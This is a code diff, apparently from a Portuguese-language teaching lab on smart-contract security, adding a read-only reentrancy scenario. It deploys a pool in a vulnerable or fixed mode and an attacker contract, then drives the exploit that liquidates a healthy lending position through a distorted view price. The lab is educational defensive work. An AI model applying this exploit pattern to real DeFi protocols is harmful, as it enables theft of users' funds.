@@ -316,6 +316,7 @@ const LEND_ABI = ['function depositCollateral(uint256)', 'function borrow(uint25
 const PRICE_ABI = ['function price() view returns (uint256)'];
 const GOV_ABI = ['function propose(address) returns (uint256)', 'function quorum() view returns (uint256)'];
 const ATK_GOV_ABI = ['function attack(uint256,uint256)'];
+const RO_ABI = ['function deposit() payable', 'function shares(address) view returns (uint256)', 'function price() view returns (uint256)', 'function registerDebt(uint256)', 'function debt(address) view returns (uint256)', 'function collateralValue(address) view returns (uint256)', 'function liquidated(address) view returns (bool)', 'function attack(address) payable'];
 const lab = {}; // estado por ataque (so memoria da aba)
 const BATCH_ABI = ['function batchTransfer(address[] receivers, uint256 value)', 'function balanceOf(address) view returns (uint256)'];
 const HALF = 2n ** 255n;
@@ -609,6 +610,41 @@ const ATTACKS = {
       const r = await simulateAndSend(g.attacker, callData(ATK_GOV_ABI, 'attack', [g.id, ethers.parseEther('1000')]), log, '0x1e8480');
       const [tre, atk] = await Promise.all([rpc('eth_getBalance', [g.gov, 'latest']), rpc('eth_getBalance', [g.attacker, 'latest'])]);
       log(r.status === '0x1' ? `Explorado: o tesouro foi para o meu contrato (${fmtEth(atk)} ETH) usando 1.000 GOV que eu nunca tive.` : `Bloqueado: a tx reverteu. O tesouro segue com ${fmtEth(tre)} ETH.`, r.status === '0x1' ? 'err' : 'ok');
+    } }],
+  },
+  ro: {
+    title: '👁️ Reentrância somente-leitura',
+    text: 'A pool de cotas guarda ETH e `price()` (uma função view) diz quanto vale cada cota. No saque ela envia o ETH ANTES de queimar as cotas. No meio do envio (no callback do atacante) o saldo já caiu mas as cotas ainda existem: `price()` devolve um valor errado, bem menor. Um terceiro (o ShareLender) confia nessa view para avaliar colateral. O atacante deposita, saca, e DENTRO do callback chama liquidate(vítima): o colateral parece valer menos que a dívida e uma posição saudável é liquidada. Nenhuma função é reentrada na pool (a view é só leitura), por isso o ReentrancyGuard não ajuda. No corrigido as cotas são queimadas antes do envio e `price()` reverte durante um saque. Você faz os dois papéis: a vítima (1 ETH de colateral, dívida de 0,8) e o atacante (contrato próprio).',
+    async rows() {
+      const r = lab.ro?.mode === cfg.mode ? lab.ro : null;
+      if (!r) return [['pool de cotas', '—', 'clique em "Preparar"']];
+      const me = wallet.address;
+      const [bal, sh, deb, val, liq] = await Promise.all([rpc('eth_getBalance', [r.pool, 'latest']), readUint(r.pool, RO_ABI, 'shares', [me]), readUint(r.lender, RO_ABI, 'debt', [me]), readUint(r.lender, RO_ABI, 'collateralValue', [me]), readUint(r.lender, RO_ABI, 'liquidated', [me])]);
+      return [['pool: ETH', short(r.pool), `${fmtEth(bal)} ETH`], ['minhas cotas (vítima)', short(me), fmtTok(sh)], ['minha dívida / valor do colateral', short(r.lender), `${fmtTok(deb)} / ${fmtTok(val)} ETH`], ['fui liquidado?', short(r.lender), liq ? 'SIM' : 'não']];
+    },
+    steps: [{ label: 'Preparar: pool de cotas e consumidor novos', async run(log) {
+      log('Criando a pool de cotas e o ShareLender que a usa como preço. Na rede de ~12 s leva cerca de 15 s. Aguarde…');
+      const r = await labApi('/api/lab/ro/new', {});
+      if (!r.pool) throw new Error(r.error ?? 'não foi possível preparar');
+      lab.ro = { ...r, mode: cfg.mode, attacker: null };
+      log(cfg.mode === 'vulnerable' ? 'Pool VULNERÁVEL: envia o ETH antes de queimar as cotas.' : 'Pool CORRIGIDA: queima as cotas antes do envio e price() reverte durante um saque.', 'ok');
+    } }, { label: 'Abrir minha posição: depositar 1 ETH na pool e registrar dívida de 0,8 ETH', async run(log) {
+      const r = lab.ro; if (r?.mode !== cfg.mode) throw new Error('prepare a pool antes (no modo atual)');
+      log('1/2: deposit() com 1 ETH: recebo 1 cota (valor do colateral = 1 ETH).');
+      await waitReceipt(await wallet.send({ to: r.pool, data: callData(RO_ABI, 'deposit'), value: '0x' + ethers.parseEther('1').toString(16), gas: '0x7a120' }), log);
+      log('2/2: registerDebt(0,8 ETH): 80% de 1 ETH, uma posição saudável (só é liquidável se o colateral valer menos que a dívida).');
+      await waitReceipt(await wallet.send({ to: r.lender, data: callData(RO_ABI, 'registerDebt', [ethers.parseEther('0.8')]), gas: '0x7a120' }), log);
+      log('Posição saudável aberta.', 'ok');
+    } }, { label: 'Atacar: implantar o contrato e chamar attack(eu) com 1 ETH', async run(log) {
+      const r = lab.ro; if (r?.mode !== cfg.mode) throw new Error('prepare a pool antes (no modo atual)');
+      if (!r.attacker) { log('Implantando ReadOnlyReentrancyAttacker(pool, lender).'); r.attacker = await deployArtifact('ReadOnlyReentrancyAttacker', 'ReadOnlyReentrancyAttacker', [r.pool, r.lender], undefined, log); }
+      log('attack(vítima = eu): o contrato deposita 1 ETH, saca tudo; no callback do saque o preço da pool está errado e ele chama lender.liquidate(eu).');
+      const data = callData(RO_ABI, 'attack', [wallet.address]), value = '0x' + ethers.parseEther('1').toString(16);
+      try { await rpc('eth_call', [{ from: wallet.address, to: r.attacker, data, value }, 'latest']); log('Simulação (eth_call): passaria.', 'ok'); }
+      catch (e) { log(`Simulação (eth_call): REVERTE → ${e.message}`, 'err'); }
+      await waitReceipt(await wallet.send({ to: r.attacker, data, value, gas: '0x1e8480' }), log);
+      const liq = await readUint(r.lender, RO_ABI, 'liquidated', [wallet.address]);
+      log(liq ? 'Explorado: a minha posição, que era saudável (dívida 0,8 de 1 ETH), foi liquidada com o preço distorcido do callback.' : 'Bloqueado: a liquidação não aconteceu; a minha posição continua saudável.', liq ? 'err' : 'ok');
     } }],
   },
 };
